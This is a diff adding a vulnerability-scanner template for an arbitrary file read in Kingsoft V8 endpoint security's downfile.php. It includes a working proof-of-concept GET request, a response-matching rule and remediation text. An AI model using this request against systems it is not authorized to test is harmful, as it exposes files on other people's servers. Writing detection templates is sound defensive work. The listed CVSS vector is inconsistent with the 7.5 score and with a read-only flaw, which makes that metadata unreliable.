@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-kingsoft-v8-downfile-fileread
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/Console/htmltopdf/downfile.php?filename=downfile.php"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "filename 参数未过滤，读取 downfile.php 自身源码验证"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      filesize($filename)
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: 金山V8终端安全
+Lang:
+  - php
+Tags:
+  - file-read
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金山V8终端安全系统 downfile.php 任意文件读取漏洞
+    Description: |
+      金山 V8 终端安全系统 /Console/htmltopdf/downfile.php 的 filename 参数直接传入 readfile，无任何过滤。
+      判定依据：读取 downfile.php 自身时响应为其 PHP 源码，包含特征字符串 filesize($filename)，该串仅存在于源码中，命中即证明任意读取。
+      已知边界：以附件头返回时扫描器仍可读取 body。
+    Solution: |
+      对 filename 参数做目录白名单校验；升级官方补丁。
+  en:
+    Name: Kingsoft V8 downfile.php Arbitrary File Read
+    Description: |
+      The filename parameter of downfile.php is passed straight to readfile without filtering. Detection: reading downfile.php returns its own source containing the unique string filesize($filename).
+      Known limits: attachment headers do not prevent body matching.
+    Solution: |
+      Whitelist the filename parameter; apply vendor patches.
